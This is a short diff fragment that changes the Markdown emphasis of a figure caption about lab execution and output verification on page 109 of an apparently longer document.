-*_Figure 109.2 — Lab execution and output verification (Page 109)_*
+*Figure 109.2 — Lab execution and output verification (Page 109)*
 
 
 ---
